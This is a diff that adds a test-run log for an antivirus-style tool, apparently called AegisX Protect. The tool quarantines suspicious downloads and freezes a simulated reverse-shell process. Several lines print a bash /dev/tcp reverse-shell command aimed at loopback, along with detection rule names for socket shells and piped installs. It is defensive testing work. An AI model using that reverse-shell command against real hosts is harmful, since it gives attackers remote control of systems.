@@ -1,0 +1,40 @@
+1) starting AegisX Protect (default settings) on /tmp/tmp.rPNyG9UCyb/Downloads …
+   running (pid 103831).
+2) simulating downloads …
+   safe-note.txt: left alone
+   evil-wallpaper.png: HELD (waiting for: keep / delete)
+   install.sh: HELD (waiting for: keep / delete)
+3) launching a reverse-shell-shaped process (closed loopback port) …
+   >>> FROZEN after ~2s (state T) <<<
+4) what the user sees:
+--- aegisx frozen
+   pid 104028  score=90  BASH_SOCKET_SHELL_V1  (từ 2026-12-23T20:37:26)
+       bash -c bash -i >& /dev/tcp/127.0.0.1/9 0>&1 & sleep 30 & wait
+       thả: aegisx thaw 104028   ·   kết thúc: aegisx thaw 104028 --kill
+--- aegisx quarantine list
+   20261223-203722-5bf95e  CRITICAL score=90  /tmp/tmp.rPNyG9UCyb/Downloads/evil-wallpaper.png
+       BASH_SOCKET_SHELL_V1, IMAGE_TRAILING_DATA · 102 bytes · sha256=48ba8ad4d699a506… · 2026-12-23T20:37:22
+   20261223-203722-a81fbb  HIGH score=75  /tmp/tmp.rPNyG9UCyb/Downloads/install.sh
+       DOWNLOAD_PIPE_SHELL_V1 · 47 bytes · sha256=abb5402bfcab2ea6… · 2026-12-23T20:37:22
+--- aegisx alerts
+   20:37:22 CRITICAL file QUARANTINED score=90 BASH_SOCKET_SHELL_V1,IMAGE_TRAILING_DATA /tmp/tmp.rPNyG9UCyb/Downloads/evil-wallpaper.png
+   20:37:22 HIGH     file QUARANTINED score=75 DOWNLOAD_PIPE_SHELL_V1 /tmp/tmp.rPNyG9UCyb/Downloads/install.sh
+   20:37:26 CRITICAL process pid=104028 score=90 BASH_SOCKET_SHELL_V1 [frozen] bash -c bash -i >& /dev/tcp/127.0.0.1/9 0>&1 & sleep 30 & wait
+--- aegisx protect-status
+   AegisX Protect  ● ĐANG BẢO VỆ   (service: inactive)
+     chế độ: freeze   tải xuống: quarantine   ngưỡng: {'notify': 60, 'quarantine': 80, 'freeze': 90}
+     đang theo dõi 1 thư mục; popup desktop: không
+     file đã quét=3 nguy hiểm=2 cách ly=2 · tiến trình đã kiểm tra=211 cảnh báo=1 đóng băng=1
+     khởi động lúc 2026-12-23T20:37:13.250587+00:00, heartbeat 5s trước
+     đang đóng băng: 1   ·   trong khu cách ly: 2
+     gần đây:
+      20:37:13 started {"mode": "freeze", "watch": ["/tmp/tmp.rPNyG9UCyb/Downloads"]}
+      20:37:22 CRITICAL file QUARANTINED score=90 BASH_SOCKET_SHELL_V1,IMAGE_TRAILING_DATA /tmp/tmp.rPNyG9UCyb/Downloads/evil-wallpaper.png
+      20:37:22 HIGH     file QUARANTINED score=75 DOWNLOAD_PIPE_SHELL_V1 /tmp/tmp.rPNyG9UCyb/Downloads/install.sh
+      20:37:26 CRITICAL process pid=104028 score=90 BASH_SOCKET_SHELL_V1 [frozen] bash -c bash -i >& /dev/tcp/127.0.0.1/9 0>&1 & sleep 30 & wait
+5) reversibility:
+   [ok] đã thả pid 104028 (SIGCONT) — tiến trình chạy tiếp
+   process state after thaw: S (S/R = running)
+   [ok] đã khôi phục /tmp/tmp.rPNyG9UCyb/Downloads/evil-wallpaper.png (hash được tin cậy, sẽ không bị cách ly lại)
+
+RESULT: PASS — unusual downloads held, threat paused, both reversible.
